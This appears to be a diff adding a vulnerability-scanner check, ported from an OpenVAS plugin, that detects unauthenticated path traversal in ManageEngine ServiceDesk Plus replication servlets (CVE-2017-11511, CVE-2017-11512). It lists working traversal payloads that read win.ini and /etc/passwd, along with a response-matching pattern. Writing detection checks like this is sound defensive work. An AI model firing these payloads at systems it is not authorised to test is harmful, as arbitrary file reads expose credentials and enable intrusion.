@@ -1,0 +1,86 @@
+# ManageEngine ServiceDesk Plus — unauthenticated arbitrary file download
+# via the /fosagent/repl/ replication servlets (CVE-2017-11511, CVE-2017-11512).
+#
+# Ported from OpenVAS/Greenbone NVT
+# 2017/zohocorp/gb_manageengine_servicedesk_mult_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.140496, GPL-2.0-only).
+#
+# The FOS (failover) replication agent exposes two servlets that build a
+# filesystem path from a request parameter without any validation and stream
+# the file back, with no authentication:
+#   - /fosagent/repl/download-file?basedir=4&filepath=<path>   (CVE-2017-11512)
+#   - /fosagent/repl/download-snapshot?name=<path>             (CVE-2017-11511)
+#
+# Proof (benign, read-only): read a world-readable OS file through a "..\"
+# traversal and match its content — win.ini ([fonts] … [extensions]) on
+# Windows, /etc/passwd (root:…:0:0:) on Linux. Nothing is written.
+#
+# Beyond the NASL, which only probes download-file:
+#   - download-snapshot (CVE-2017-11511) is probed too, so a build where only
+#     that servlet is reachable is not missed;
+#   - each payload is also sent with the backslashes percent-encoded (%5c), for
+#     front ends / newer Tomcat connectors that reject a raw "\" in the
+#     request line (400) — the servlet sees the same decoded parameter;
+#   - the match requires an HTTP 200 status line, and win.ini must show both
+#     the [fonts] and [extensions] sections (not a lone word).
+#
+# tcp_connect (raw HTTP/1.0) keeps the traversal bytes verbatim — reqwest would
+# normalise/encode them.
+uid: da9ebeb0-1d58-4ce3-ab7c-fe148a86ebc5
+name: "ManageEngine ServiceDesk Plus fosagent Arbitrary File Download (CVE-2017-11511, CVE-2017-11512)"
+description: |
+  Unauthenticated path traversal in the ServiceDesk Plus FOS replication
+  servlets (/fosagent/repl/download-file and /fosagent/repl/download-snapshot)
+  lets a remote attacker download arbitrary files. Confirmed by reading
+  win.ini or /etc/passwd through the traversal and matching the file content.
+cves: [CVE-2017-11511, CVE-2017-11512]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [manageengine, servicedesk-plus, zoho, path-traversal, file-read, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2017-11511"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2017-11512"
+  - "https://www.tenable.com/security/research/tra-2017-31"
+  - "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2017/CVE-2017-11512.yaml"
+
+steps:
+  # One raw HTTP/1.0 request per (servlet, encoding, target file); the match
+  # step below runs for each item and the first confirmed read stops the loop.
+  # Windows first: ServiceDesk Plus is mostly deployed on Windows.
+  - id: traversal-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /fosagent/repl/{{probe}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: probe_resp
+    loop:
+      var: probe
+      over:
+        # CVE-2017-11512 — download-file, NASL payload (crap("..\", 30) + file)
+        - 'download-file?basedir=4&filepath=..\..\..\..\..\..\..\..\..\..\windows/win.ini'
+        - 'download-file?basedir=4&filepath=..\..\..\..\..\..\..\..\..\..\etc/passwd'
+        # CVE-2017-11511 — download-snapshot, same traversal in name=
+        - 'download-snapshot?name=..\..\..\..\..\..\..\..\..\..\windows/win.ini'
+        - 'download-snapshot?name=..\..\..\..\..\..\..\..\..\..\etc/passwd'
+        # Same four with %5c-encoded backslashes (strict request-line parsers)
+        - 'download-file?basedir=4&filepath=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini'
+        - 'download-file?basedir=4&filepath=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd'
+        - 'download-snapshot?name=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini'
+        - 'download-snapshot?name=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd'
+
+  - id: file-content-match
+    action: match
+    source: probe_resp.banner
+    # HTTP 200 + win.ini sections or a passwd root entry in the body.
+    pattern: "^HTTP/1\\.[01] 200[\\s\\S]*?(root:[^:\\r\\n]*:0:0:|\\[fonts\\][\\s\\S]{0,2000}?\\[extensions\\])"
+    on_match:
+      finding:
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "Arbitrary file read via GET /fosagent/repl/{{probe}} — OS file content returned: {{probe_resp.banner}}"
+      stop: true
